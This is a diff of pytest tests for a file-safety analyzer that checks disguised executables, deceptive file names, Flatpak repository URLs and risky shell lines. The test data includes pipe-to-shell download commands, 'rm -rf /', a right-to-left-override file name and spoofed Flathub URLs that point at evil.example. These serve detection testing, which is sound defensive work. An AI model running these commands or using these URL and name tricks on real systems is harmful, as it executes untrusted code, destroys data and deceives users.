@@ -96,6 +96,23 @@ def test_disguised_executable_and_double_extension(write):
     assert r.has("disguised-executable")
 
 
+def test_word_document_is_a_document(write):
+    r = analyze_file(write("contract.doc", build_msi("Contract", "Someone", clsid=b"\0" * 16)))
+    assert r.format == "ole-document" and not r.findings
+    assert analyze_file(write("contract.doc", build_msi("Setup", "Someone"))).has("disguised-executable")
+
+
+def test_unknown_architecture_is_short(write):
+    for name, data in (("a.deb", build_deb("x", arch="\u202e" + "a" * 290)), ("a.msi", build_msi("x", "y", "b" * 200))):
+        architecture = analyze_file(write(name, data)).architecture
+        assert architecture.isprintable() and 0 < len(architecture) <= 20
+
+
+@pytest.mark.parametrize("mode,runs", [(0o654, False), (0o744, True)])
+def test_executable_for_its_owner(write, mode, runs):
+    assert analyze_file(write("a.sh", "#!/bin/sh\n", mode)).executable_bit is runs
+
+
 def test_rtlo_name(write):
     r = analyze_file(write("invoice\u202efdp.exe", build_pe({})))
     assert r.has("deceptive-name")
@@ -185,6 +202,7 @@ FLATHUB = "https://dl.flathub.org/repo/"
         f"Url={FLATHUB}\n" + "# padding\n" * 2000 + "Url=https://evil.example/repo\n",
         f"Url={FLATHUB}\nRuntimeRepo=https://evil.example/runtime.flatpakrepo\n",
         "Url=http://dl.flathub.org/repo/\n",
+        "Url=https://dl.flathub.org:x@evil.example/repo/\n",
     ],
 )
 def test_flatpakref_address_flatpak_uses(write, body):
@@ -200,7 +218,14 @@ def test_flathub_ref_has_no_warning(write):
 
 
 @pytest.mark.parametrize(
-    "data", ["<html>404</html>", "[Flatpak Ref]\ngarbage\n", "[Flatpak Ref]\n" + "#\n" * (1 << 19) + "Name=a\n"]
+    "data",
+    [
+        "<html>404</html>",
+        "[Flatpak Ref]\ngarbage\n",
+        "[Flatpak Ref]\n" + "#\n" * (1 << 19) + "Name=a\n",
+        f"[Flatpak Ref]\nUrl=https://dl.flathub.org:{'a' * 300}@evil.example/repo/\n",
+        f"[Flatpak Ref]\nUrl={FLATHUB}\nRuntimeRepo=https://dl.flathub.org:{'a' * 300}@evil.example/repo/\n",
+    ],
 )
 def test_broken_flatpakref_is_damaged(write, data):
     assert analyze_file(write("app.flatpakref", data)).has("damaged")
@@ -349,6 +374,7 @@ def test_script_patterns_are_linear(write, line):
         ("curl -fsSL https://x.example/i.sh | sh", "download-and-run"),
         ("curl -s x | sudo -E bash -", "download-and-run"),
         ("wget -qO- x | /bin/sh", "download-and-run"),
+        ("wget -O - x | sudo -u root -H bash", "download-and-run"),
         ("bash <(curl -s x)", "download-and-run"),
         ('sh -c "$(curl -fsSL x)"', "download-and-run"),
         ("rm -rf /", "recursive-delete"),
